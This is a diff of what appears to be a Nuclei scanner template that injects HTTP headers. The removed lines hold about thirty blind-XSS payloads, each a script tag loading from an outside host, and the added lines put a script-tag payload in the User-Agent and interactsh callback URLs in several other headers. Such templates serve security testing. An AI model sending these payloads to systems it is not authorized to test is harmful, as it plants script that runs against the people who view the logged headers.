@@ -21,39 +21,18 @@ http:
     redirects: true
     max-redirects: 5
     headers:
-      User-Agent: "Mozilla UA-Canary12345 '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      Gibberish: "GIBBERISH-Canary12345.{{Hostname}} '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      Referer: "https://RF-Canary12345.example/'><script src=\"https://vijaysutar.bxss.in\"></script>"
-      Cookie: "CK-Canary12345=qwertyCK '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      Origin: "https://OR-Canary12345.example '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-Forwarded-For: "XFF-Canary12345.{{Hostname}} '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-Forwarded-Host: "XFH-Canary12345.example '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-Forwarded-Server: "XFS-Canary12345.example '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      Forwarded: "for=XFFWD-Canary12345;host=XFH-Canary12345.example '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-Real-IP: "XRI-Canary12345.{{Hostname}} '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-Client-IP: "XCI-Canary12345.{{Hostname}} '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-Remote-IP: "XRIP-Canary12345.{{Hostname}} '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-Remote-Addr: "XRA-Canary12345.{{Hostname}} '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      True-Client-IP: "TCI-Canary12345.{{Hostname}} '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      CF-Connecting-IP: "CFIP-Canary12345.{{Hostname}} '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      Fastly-Client-IP: "FIP-Canary12345.{{Hostname}} '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-Host: "XH-Canary12345.example '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-Original-Host: "XOH-Canary12345.example '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-HTTP-Host-Override: "XHHO-Canary12345.example '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-Original-URL: "/XOU-Canary12345'><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-Rewrite-URL: "/XRU-Canary12345'><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-Original-URI: "/XOI-Canary12345'><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-Custom-IP-Authorization: "XCIA-Canary12345.{{Hostname}} '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      From: "FROM-Canary12345@example.com '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      Contact: "CONTACT-Canary12345@example.com '><script src=\"https://vijaysutar.bxss.in\"></script>"
-      Accept: "text/html,application/xhtml+xml;X-ACCEPT-Canary12345'><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-Wap-Profile: "http://XWP-Canary12345.example/'><script src=\"https://vijaysutar.bxss.in\"></script>"
-      Profile: "http://PROFILE-Canary12345.example/'><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-Requested-With: "XMLHttpRequest-XRW-Canary12345'><script src=\"https://vijaysutar.bxss.in\"></script>"
-      X-Http-DestinationURL: "https://XHD-Canary12345.example/'><script src=\"https://vijaysutar.bxss.in\"></script>"
-      Traceparent: "00-XTP-Canary12345'><script src=\"https://vijaysutar.bxss.in\"></script>"
-      Via: "1.1 VIA-Canary12345.example '><script src=\"https://vijaysutar.bxss.in\"></script>"
+      Referer: "https://{{interactsh-url}}/"
+      Origin: "https://{{interactsh-url}}"
+      X-Forwarded-For: "{{interactsh-url}}"
+      X-Forwarded-Host: "{{interactsh-url}}"
+      X-Forwarded-Server: "{{interactsh-url}}"
+      X-Original-Host: "{{interactsh-url}}"
+      X-Original-URL: "/{{interactsh-url}}"
+      X-Rewrite-URL: "/{{interactsh-url}}"
+      User-Agent: "Mozilla/5.0 <script src=\"https://{{interactsh-url}}\"></script>"
     matchers:
-      - type: status
-        status:
-          - 200
+      - type: word
+        part: interactsh_protocol
+        words:
+          - "dns"
+          - "http"
